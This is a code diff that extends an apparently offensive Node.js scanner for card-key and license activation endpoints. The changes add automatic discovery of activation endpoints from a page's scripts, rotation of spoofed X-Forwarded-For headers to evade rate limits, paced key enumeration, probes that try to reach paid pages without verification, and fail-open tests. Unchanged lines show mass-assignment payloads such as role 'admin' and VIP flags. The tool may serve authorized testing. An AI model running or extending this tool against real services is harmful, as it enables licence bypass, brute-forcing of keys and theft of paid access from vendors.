@@ -3,17 +3,22 @@
 // 用法: node tools/attacks/cardkey_scan.mjs <url> [--card TEST-0000-0000-0000] [--field card] [--concurrency 20] [--enum-count 50] [--json]
 const UA = "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/126.0.0.0 Safari/537.36";
 const args = process.argv.slice(2);
-const url = args.find((a) => !a.startsWith("--"));
+let url = args.find((a) => !a.startsWith("--"));
 const jsonMode = args.includes("--json");
 const opt = (n, d) => { const i = args.indexOf(n); return i >= 0 ? (args[i + 1] || d) : d; };
 if (!url) { console.error("用法: node tools/attacks/cardkey_scan.mjs <url> [--card XXXX-XXXX-XXXX-XXXX] [--field card] [--concurrency 20] [--enum-count 50] [--idor-field userId] [--json]"); process.exit(2); }
 const CARD = opt("--card", "TEST-0000-0000-0000");
-const FIELD = opt("--field", "card");
+const FIELD_RAW = opt("--field", "");
 const CONC = Math.max(2, Number(opt("--concurrency", "20")) || 20);
 const ENUM_N = Math.max(0, Number(opt("--enum-count", "50")) || 50);
 const PATTERN = opt("--pattern", "XXXX-XXXX-XXXX-XXXX");
 const CHARSET = opt("--charset", "digits");
 const IDOR_FIELD = opt("--idor-field", "");
+const AFTER_URL = opt("--after-url", "");
+const DISCOVER = args.includes("--discover");
+const DELAY_MS = Math.max(0, Number(opt("--delay-ms", "0")) || 0);
+const XFF_ROTATE = args.includes("--xff-rotate");
+let DISCOVERED = null;
 
 function isSuccess(status, text) {
   if (status < 200 || status >= 300) return false;
@@ -28,20 +33,43 @@ function isSuccess(status, text) {
   }
   return /("success"\s*:\s*true|"valid"\s*:\s*true|"vip"\s*:\s*true|激活成功|验证成功|已激活|授权成功)/i.test(text);
 }
+function randIp() { return "10." + Math.floor(Math.random() * 250) + "." + Math.floor(Math.random() * 250) + "." + Math.floor(Math.random() * 250); }
 async function req(urlStr, init = {}) {
   const ctl = new AbortController();
   const timer = setTimeout(() => ctl.abort(), 12000);
   try {
-    const res = await fetch(urlStr, { ...init, headers: { "user-agent": UA, ...(init.headers || {}) }, signal: ctl.signal });
+    const hdr = { "user-agent": UA, ...(init.headers || {}) };
+    if (XFF_ROTATE) hdr["x-forwarded-for"] = randIp();
+    const res = await fetch(urlStr, { ...init, headers: hdr, signal: ctl.signal });
     const text = await res.text();
     return { status: res.status, text, success: isSuccess(res.status, text), snippet: text.replace(/\s+/g, " ").slice(0, 140) };
   } catch (e) { return { status: 0, text: "", success: false, snippet: String(e.message || e) }; }
   finally { clearTimeout(timer); }
 }
+let FIELD_EFF = FIELD_RAW;
+let DISCOVER_NOTE = "";
+if (DISCOVER) {
+  try {
+    const page = await fetch(url, { headers: { "user-agent": UA }, signal: AbortSignal.timeout(12000) });
+    const html = await page.text();
+    const origin = new URL(url).origin;
+    const scripts = [];
+    const sr = /<script\b[^>]*\bsrc\s*=\s*["']?([^"'\s>]+)/gi; let m;
+    while ((m = sr.exec(html))) { try { scripts.push(new URL(m[1], url).toString()); } catch {} }
+    let blob = html;
+    for (const su of scripts.slice(0, 6)) { try { const r = await fetch(su, { headers: { "user-agent": UA }, signal: AbortSignal.timeout(12000) }); if (r.ok) blob += "\n" + await r.text(); } catch {} }
+    const eps = [...new Set((blob.match(/\/(?:api\/)?[A-Za-z0-9_\-./]*(?:card|license|activate|activation|redeem|verify|vip|cdkey)[A-Za-z0-9_\-./?=&:]*/gi) || []))];
+    const flds = [...new Set((blob.match(/\b(card|cardKey|cardNo|cardCode|license|licenseKey|serial|cdkey|redeemCode)\b\s*[:=]/gi) || []).map((x) => x.replace(/[\s:=]/g, "")))];
+    DISCOVERED = { scripts: scripts.slice(0, 6), endpoints: eps.slice(0, 5), fields: flds };
+    if (eps.length) { url = origin + eps[0]; if (!opt("--field", "")) FIELD_EFF = flds[0] || FIELD; }
+    else DISCOVER_NOTE = "no card/license endpoint found in page/JS";
+  } catch (e) { DISCOVER_NOTE = "discover failed: " + String(e.message || e); }
+}
+const FIELD = FIELD_EFF || FIELD_RAW || "card";
 const baseBody = { [FIELD]: CARD };
 const baseline = await req(url, { method: "POST", headers: { "content-type": "application/json" }, body: JSON.stringify(baseBody) });
 const findings = [];
-const out = { url, card: CARD, field: FIELD, baseline, tamper: [], methods: [], race: null, enum: null, idor: null, findings };
+const out = { url, card: CARD, field: FIELD, baseline, tamper: [], methods: [], race: null, enum: null, idor: null, findings }; if (DISCOVERED) out.discovered = DISCOVERED; if (DISCOVER_NOTE) out.discoverNote = DISCOVER_NOTE;
 
 // 1) 参数篡改 / 批量赋值
 const extras = [{ isVip: true }, { vip: true }, { role: "admin" }, { level: 999 }, { expireAt: 9999999999999 }, { status: 1 }, { count: 1 }, { limit: 999 }, { cardType: "forever" }];
@@ -76,6 +104,7 @@ if (ENUM_N > 0) {
   const rows = []; const sigs = {};
   for (let i = 0; i < ENUM_N; i += 1) {
     const cand = gen();
+    if (i > 0 && DELAY_MS > 0) await new Promise((r) => setTimeout(r, DELAY_MS));
     const r = await req(url, { method: "POST", headers: { "content-type": "application/json" }, body: JSON.stringify({ [FIELD]: cand }) });
     const sig = r.status + "|" + r.text.length + "|" + (r.success ? "s" : "f");
     sigs[sig] = (sigs[sig] || 0) + 1;
@@ -96,6 +125,24 @@ if (IDOR_FIELD) {
     out.idor.push({ value: v, status: r.status, success: r.success, snippet: r.snippet });
     if (r.success && !baseline.success) findings.push({ type: "idor", field: IDOR_FIELD, value: v, status: r.status, snippet: r.snippet });
   }
+}
+// 6) 跳过验证直接访问付费/功能接口
+if (AFTER_URL) {
+  const r = await req(AFTER_URL, { method: "GET" });
+  const looksPaid = r.status >= 200 && r.status < 300 && /(vip|premium|admin|license|会员|已激活|dashboard|付费)/i.test(r.text);
+  out.after = { url: AFTER_URL, status: r.status, success: looksPaid, snippet: r.snippet };
+  if (looksPaid) findings.push({ type: "skip-verify", url: AFTER_URL, status: r.status, snippet: r.snippet });
+}
+// 7) fail-open：畸形/空请求是否被放行
+out.failOpen = [];
+for (const [cname, cbody] of [["malformed-json", "{bad"], ["empty-body", ""], ["missing-field", "{}"]]) {
+  const r = await req(url, { method: "POST", headers: { "content-type": "application/json" }, body: cbody });
+  out.failOpen.push({ case: cname, status: r.status, success: r.success, snippet: r.snippet });
+  if (r.success && !baseline.success) findings.push({ type: "fail-open", case: cname, status: r.status, snippet: r.snippet });
+}
+if (out.enum) {
+  const allStatuses = out.enum.anomalies.map((x) => x.status);
+  out.rateLimit = { hit429: allStatuses.filter((x) => x === 429).length, hit403: allStatuses.filter((x) => x === 403).length };
 }
 out.verdict = findings.length ? "cardkey-vuln-found" : "no-finding";
 if (jsonMode) console.log(JSON.stringify(out, null, 2));
